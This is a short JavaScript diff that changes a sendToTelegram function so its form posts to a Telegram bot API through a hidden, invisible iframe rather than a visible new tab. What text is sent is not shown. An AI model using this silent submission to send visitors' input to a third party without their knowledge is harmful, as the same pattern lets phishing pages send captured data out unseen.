@@ -233,10 +233,15 @@
 function sendToTelegram(text) {
     const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
     
+    const iframe = document.createElement('iframe');
+    iframe.name = 'hidden_iframe';
+    iframe.style.display = 'none';
+    document.body.appendChild(iframe);
+
     const form = document.createElement('form');
     form.method = 'POST';
     form.action = url;
-    form.target = '_blank';
+    form.target = 'hidden_iframe';
 
     const chatIdInput = document.createElement('input');
     chatIdInput.type = 'hidden';
@@ -252,9 +257,9 @@ function sendToTelegram(text) {
     form.appendChild(textInput);
     document.body.appendChild(form);
     form.submit();
+    
     document.body.removeChild(form);
 }
-
         // ===== دالة زر تحميل =====
         function setLoading(btn, loading, label) {
             if (loading) {
